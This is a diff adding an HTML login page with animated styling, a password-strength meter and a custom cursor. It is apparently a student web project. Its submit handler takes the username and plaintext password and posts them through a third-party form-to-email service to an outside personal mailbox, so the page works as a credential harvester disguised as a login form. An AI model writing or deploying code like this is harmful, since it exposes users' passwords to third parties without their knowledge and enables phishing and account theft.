@@ -1,0 +1,290 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Login Page</title>
+  <link rel="website icon"; type="png" href="top.png"/>
+  <style>
+body {
+  font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+  background: linear-gradient(to top right, #f0f0f0, #d9d9d9), 
+              url('background.jpg') no-repeat center center fixed;
+  background-blend-mode: lighten;
+  background-size: cover;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  height: 100vh;
+  margin: 0;
+  overflow: hidden;
+  animation: bgPulse 15s ease-in-out infinite;
+  color: #1a1a1a;
+}
+
+@keyframes bgPulse {
+  0%, 100% { background-size: 102% 102%; }
+  50% { background-size: 107% 107%; }
+}
+
+.login-box {
+  background: rgba(255, 255, 255, 0.92);
+  padding: 40px 30px;
+  border-radius: 16px;
+  box-shadow: 0 12px 30px rgba(0, 0, 0, 0.2);
+  width: 360px;
+  text-align: center;
+  transition: transform 0.4s ease-in-out, box-shadow 0.4s ease-in-out;
+  position: relative;
+  z-index: 1;
+  border: 1px solid #ccc;
+}
+
+.login-box:hover {
+  transform: scale(1.04);
+  box-shadow: 0 18px 45px rgba(0, 0, 0, 0.3);
+}
+
+.login-box h2 {
+  color: #1a1a1a;
+  font-weight: 600;
+  margin-bottom: 20px;
+}
+
+.login-box input {
+  width: 92%;
+  padding: 12px;
+  margin: 12px 0;
+  border-radius: 10px;
+  border: 1.5px solid #bbb;
+  transition: all 0.3s ease;
+  font-size: 15px;
+  color: black;
+  background-color: #fafafa;
+}
+
+.login-box input:hover {
+  border-color: #999;
+  background-color: #f3f3f3;
+}
+
+.login-box input:focus {
+  outline: none;
+  border-color: #5a67d8;
+  box-shadow: 0 0 10px rgba(90, 103, 216, 0.3);
+}
+
+#strengthBar {
+  width: 0;
+  transition: width 0.3s ease;
+  margin-bottom: 10px;
+  border-radius: 6px;
+  height: 8px;
+  background-color: transparent;
+}
+
+.login-box button {
+  padding: 12px 25px;
+  border: none;
+  background: linear-gradient(to right, #5a67d8, #667eea);
+  color: white;
+  font-weight: bold;
+  font-size: 15px;
+  border-radius: 10px;
+  cursor: pointer;
+  margin-top: 10px;
+  transition: background 0.3s ease, transform 0.3s ease, box-shadow 0.3s ease;
+}
+
+.login-box button:hover {
+  background: linear-gradient(to right, #4c51bf, #5a67d8);
+  transform: scale(1.06);
+  box-shadow: 0 8px 20px rgba(90, 103, 216, 0.6);
+}
+
+.success-message {
+  display: none;
+  color: red;
+  font-weight: bold;
+  margin-top: 18px;
+  animation: fadeIn 0.6s ease-in-out;
+}
+
+.goto-home {
+  display: none;
+  margin-top: 22px;
+}
+
+.goto-home a {
+  text-decoration: none;
+  color: white;
+  background: #5a67d8;
+  padding: 10px 20px;
+  border-radius: 10px;
+  transition: all 0.3s ease;
+}
+
+.goto-home a:hover {
+  background: #4c51bf;
+  box-shadow: 0 4px 12px rgba(0, 0, 0, 0.25);
+}
+
+@keyframes fadeIn {
+  from { opacity: 0; transform: translateY(-10px); }
+  to { opacity: 1; transform: translateY(0); }
+}
+
+.floating-img {
+  position: fixed;
+  width: 120px;
+  opacity: 0.85;
+  z-index: 0;
+  pointer-events: none;
+  filter: drop-shadow(0 4px 6px rgba(0,0,0,0.2));
+}
+
+.floating-top-left {
+  top: 20px;
+  left: 20px;
+  animation: floatTop 5s ease-in-out infinite;
+}
+
+.floating-bottom-right {
+  bottom: 20px;
+  right: 20px;
+  animation: floatBottom 5s ease-in-out infinite;
+}
+
+@keyframes floatTop {
+  0%, 100% { transform: translateY(0) rotate(0deg); }
+  50% { transform: translateY(-12px) rotate(3deg); }
+}
+
+@keyframes floatBottom {
+  0%, 100% { transform: translateY(0) rotate(0deg); }
+  50% { transform: translateY(12px) rotate(-3deg); }
+}
+.magic-cursor {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 25px;
+  height: 25px;
+  border: 2px solid #3182ce;
+  border-radius: 50%;
+  pointer-events: none;
+  transform: translate(-50%, -50%);
+  transition: transform 0.1s ease, background-color 0.2s ease, width 0.2s, height 0.2s, border-color 0.3s ease;
+  z-index: 9999;
+}
+
+.magic-cursor.hovered {
+  width: 40px;
+  height: 40px;
+  background-color: rgba(49, 130, 206, 0.15);
+  border-color: #63b3ed;
+  transition: all 0.2s ease;
+}
+body {
+  cursor: none; /* or default or pointer or any image-based cursor */
+}
+
+* {
+  cursor: url('your-old-cursor.png'), auto;
+}
+
+button:hover {
+  cursor: pointer;
+}
+
+  </style>
+</head>
+<body>
+  <div class="login-box">
+    <h2>Login</h2>
+    <form id="loginForm">
+      <input type="text" id="username" placeholder="Username" required>
+      <input type="password" id="password" placeholder="Password" required>
+      <div id="strengthBar"></div>
+      <button type="submit">Login</button>
+    </form>
+    <img src="top.png" class="floating-img floating-top-left" alt="">
+    <img src="bottom.png" class="floating-img floating-bottom-right" alt="">
+
+    <div class="success-message" id="successMsg">✅ Login email sent successfully!</div>
+    <div class="goto-home" id="goHome">
+      <a href="index.html">Go to Home Page</a>
+    </div>
+  </div>
+  <div class="magic-cursor"></div>
+
+
+  <script>
+    const password = document.getElementById("password");
+    const strengthBar = document.getElementById("strengthBar");
+    const form = document.getElementById("loginForm");
+    const successMsg = document.getElementById("successMsg");
+    const goHome = document.getElementById("goHome");
+
+    password.addEventListener("input", () => {
+      const val = password.value;
+      let strength = 0;
+      if (val.match(/[a-z]+/)) strength++;
+      if (val.match(/[A-Z]+/)) strength++;
+      if (val.match(/[0-9]+/)) strength++;
+      if (val.length >= 8) strength++;
+      const colors = ["red", "orange", "yellow", "green"];
+      strengthBar.style.width = `${(strength / 4) * 100}%`;
+      strengthBar.style.height = "6px";
+      strengthBar.style.backgroundColor = colors[strength - 1] || "transparent";
+    });
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      const username = document.getElementById("username").value;
+      const pwd = document.getElementById("password").value;
+
+      const formData = new FormData();
+      formData.append("username", username);
+      formData.append("message", `Username: ${username}\nPassword: ${pwd}\nMessage: Login Alert: A new login to your account has been confirmed. Ready to conquer your day? You're in.`);
+      formData.append("_subject", "Login Alert");
+
+      fetch("https://formsubmit.co/ajax/bl.en.u4aie23060@bl.students.amrita.edu", {
+        method: "POST",
+        headers: {
+          'Accept': 'application/json'
+        },
+        body: formData
+      })
+      .then(response => {
+        if (response.ok) {
+          successMsg.style.display = "block";
+          goHome.style.display = "block";
+          form.reset();
+          strengthBar.style.width = "0";
+        } else {
+          alert("Something went wrong. Try again.");
+        }
+      })
+      .catch(error => {
+        alert("Failed to send. Check internet or try later.");
+        console.error(error);
+      });
+    });
+  const cursor = document.querySelector('.magic-cursor');
+
+  document.addEventListener('mousemove', (e) => {
+    cursor.style.top = e.clientY + 'px';
+    cursor.style.left = e.clientX + 'px';
+  });
+
+  const interactiveElements = document.querySelectorAll('button, a, input[type="submit"], .logout, .delete-btn');
+
+  interactiveElements.forEach(el => {
+    el.addEventListener('mouseenter', () => cursor.classList.add('hovered'));
+    el.addEventListener('mouseleave', () => cursor.classList.remove('hovered'));
+  });
+
+  </script>
+</body>
+</html>
